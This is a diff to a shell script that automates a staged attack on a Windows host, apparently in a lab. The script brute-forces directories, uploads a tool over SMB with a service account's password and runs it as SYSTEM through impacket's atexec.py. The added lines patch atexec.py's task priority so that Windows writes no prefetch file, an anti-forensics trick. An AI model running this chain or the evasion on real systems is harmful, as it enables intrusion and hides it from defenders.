@@ -43,7 +43,7 @@ smb() {
 }
 
 run_on_target() {
-  python3 "$EXAMPLES/atexec.py" "svc_backup:$PASSWORD@$TARGET" "$1" </dev/null 2>&1 || true
+  python3 atexec.py "svc_backup:$PASSWORD@$TARGET" "$1" </dev/null 2>&1 || true
 }
 
 [[ $# -eq 0 ]] || die "usage: stage.sh"
@@ -57,6 +57,10 @@ done
 
 mkdir -p "$WORK_DIR"
 cd "$WORK_DIR"
+# Windows writes no prefetch file for what a task runs at impacket's low priority 7;
+# 4 is normal.
+sed 's#<Priority>7</Priority>#<Priority>4</Priority>#' "$EXAMPLES/atexec.py" >atexec.py
+grep -q '<Priority>4</Priority>' atexec.py || die "atexec.py has no task priority to change"
 
 say "1. Recon and directory brute force"
 request 200 /
@@ -92,7 +96,7 @@ output=$(smb svc_backup "$PASSWORD" 'use C$' 'cd /LabStage' 'get whoami.exe' exi
 [[ -s whoami.exe ]] || die "could not fetch C:\\LabStage\\whoami.exe (run Stage-Web01Local.ps1 first): $output"
 cp whoami.exe "$TOOL"
 output=$(smb svc_backup "$PASSWORD" 'use C$' 'cd /Users/Public' "put $TOOL" "ls $TOOL" exit)
-grep -q "^-rw.* $TOOL" <<<"$output" || die "the upload failed: $output"
+grep -q "^ *-rw.* $TOOL" <<<"$output" || die "the upload failed: $output"
 say "uploaded C:\\Users\\Public\\$TOOL"
 output=$(run_on_target "C:\\Users\\Public\\$TOOL")
 grep -qi 'nt authority\\system' <<<"$output" || die "the tool did not run: $output"
